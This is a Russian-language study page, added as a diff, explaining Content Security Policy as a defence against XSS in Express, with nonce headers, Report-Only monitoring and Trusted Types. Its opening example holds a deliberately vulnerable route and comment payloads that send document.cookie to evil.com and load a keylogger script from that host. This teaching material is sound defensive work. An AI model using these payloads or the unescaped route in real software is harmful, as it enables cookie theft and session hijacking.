@@ -1,0 +1,90 @@
+---
+title: "CSP (Content Security Policy)"
+description: "CSP — HTTP-заголовок с явным whitelist-ом разрешённых источников скриптов, стилей, фреймов и других ресурсов; правильно настроенный CSP блок"
+---
+
+<p>CSP — HTTP-заголовок с явным whitelist-ом разрешённых источников скриптов, стилей, фреймов и других ресурсов; правильно настроенный CSP блокирует большинство XSS-атак даже при наличии уязвимости в коде; вопрос встречается в security-фокусированных компаниях и требует знания директив, nonce и report механизма.</p>
+
+```javascript
+// ATTACK: Inline script injection при отсутствии CSP
+// Сервер отдаёт страницу без заголовка Content-Security-Policy.
+
+// Уязвимый роут (Reflected XSS):
+app.get('/profile', (req, res) =&gt; {
+  const name = req.query.name;
+  // ?name=&lt;script&gt;fetch('//evil.com/steal?c='+btoa(document.cookie))&lt;/script&gt;
+  res.send(`&lt;html&gt;&lt;body&gt;&lt;h1&gt;Hello, ${name}!&lt;/h1&gt;&lt;/body&gt;&lt;/html&gt;`);
+  // Без CSP браузер выполнит &lt;script&gt; с полными правами страницы.
+  // Атака: кража cookies, session hijacking, перенаправление, UI-redressing.
+});
+
+// ATTACK: Загрузка внешнего скрипта через инъекцию
+// Инъектировано: &lt;script src="https://evil.com/keylogger.js"&gt;&lt;/script&gt;
+// Без CSP браузер загрузит и выполнит внешний скрипт.
+
+```
+
+```javascript
+// MITIGATION: строгий CSP с nonce (per-request случайное значение)
+const crypto = require('crypto');
+
+app.use((req, res, next) =&gt; {
+  const nonce = crypto.randomBytes(16).toString('base64');
+  res.locals.cspNonce = nonce;
+  res.setHeader('Content-Security-Policy', [
+    "default-src 'self'",
+    `script-src  'self' 'nonce-${nonce}' 'strict-dynamic'`, // nonce + динамические скрипты
+    "style-src   'self' 'unsafe-inline'",               // или nonce для строгого режима
+    "img-src     'self' data: https://cdn.example.com",
+    "connect-src 'self' https://api.example.com wss://api.example.com",
+    "font-src    'self' https://fonts.gstatic.com",
+    "frame-src   'none'",                               // запретить фреймы (clickjacking)
+    "frame-ancestors 'none'",                           // запретить вставку нас в iframe
+    "base-uri    'self'",                               // предотвращает base-tag injection
+    "form-action 'self'",                               // куда можно отправлять формы
+    "upgrade-insecure-requests",                        // HTTP → HTTPS автоматически
+  ].join('; '));
+  next();
+});
+// В шаблоне: &lt;script nonce="&lt;%= cspNonce %&gt;"&gt;/* inline JS */&lt;/script&gt;
+// Инъектированный &lt;script&gt; без nonce → заблокирован браузером
+
+```
+
+```javascript
+// CSP Report-Only + мониторинг нарушений
+app.use((req, res, next) =&gt; {
+  const nonce = crypto.randomBytes(16).toString('base64');
+  res.locals.cspNonce = nonce;
+  // Report-Only: не блокирует, только отправляет отчёты — безопасно тестировать
+  res.setHeader('Content-Security-Policy-Report-Only', [
+    "default-src 'self'",
+    `script-src  'self' 'nonce-${nonce}'`,
+    "report-to   csp-violations",                       // Reporting API (современный)
+    "report-uri  /csp-report",                          // legacy fallback
+  ].join('; '));
+  next();
+});
+
+app.post('/csp-report', express.json({ type: 'application/csp-report' }), (req, res) =&gt; {
+  const r = req.body['csp-report'];
+  logger.warn('CSP violation', {
+    directive: r['violated-directive'],
+    blocked:   r['blocked-uri'],
+    source:    r['source-file'],
+    line:      r['line-number'],
+  });
+  res.sendStatus(204);
+});
+
+// Trusted Types: принудительная защита от DOM-инъекций на уровне API
+// Content-Security-Policy: require-trusted-types-for 'script'
+// → .innerHTML = string вызывает TypeError runtime — нужен TrustedHTML-объект
+
+```
+
+<pre class="ascii">CSP Directive Flow&#10;&#10;  Browser fetches resource (script / img / font / frame / XHR / WS)&#10;          |&#10;          v&#10;  CSP header present on page?&#10;      |YES                    |NO -&gt; allow (no policy)&#10;          |&#10;          v&#10;  Map resource type to directive:&#10;    &lt;script&gt;          -&gt; script-src&#10;    &lt;style&gt;/&lt;link&gt;    -&gt; style-src&#10;    &lt;img&gt;/CSS bg      -&gt; img-src&#10;    fetch/XHR/WS      -&gt; connect-src&#10;    &lt;iframe&gt;          -&gt; frame-src&#10;    @font-face        -&gt; font-src&#10;    (no match)        -&gt; default-src (fallback)&#10;          |&#10;          v&#10;  Check source against directive values:&#10;    'self'            -&gt; same origin only&#10;    'nonce-XYZ'       -&gt; element attribute nonce='XYZ'&#10;    'strict-dynamic'  -&gt; trust scripts created by nonce-scripts&#10;    https://cdn.x.com -&gt; explicit allowed origin&#10;    'unsafe-inline'   -&gt; any inline code   &lt;- weakens CSP!&#10;    'unsafe-eval'     -&gt; eval/Function()   &lt;- weakens CSP!&#10;          |&#10;       ALLOW          BLOCK&#10;          |              |&#10;          |          If report-to/report-uri -&gt; send violation report&#10;          v              v&#10;    load resource   refuse + console error</pre>
+
+<p class="summary"><strong>Итог:</strong> CSP с nonce блокирует XSS-инъекции на уровне браузера даже при наличии уязвимости; начинайте с Report-Only режима для сбора нарушений перед включением enforcement.</p>
+
+<aside class="gotcha"><strong>Подвох:</strong> <code>unsafe-inline</code> + <code>unsafe-eval</code> в script-src практически отключают защиту CSP — они нужны только для legacy-кода, и это технический долг. <code>strict-dynamic</code> позволяет nonce-скриптам создавать новые скрипты — необходимо для webpack-runtime, но расширяет attack surface. CDN-хост с JSONP-endpoint в allowlist script-src полностью обходит CSP.</aside>
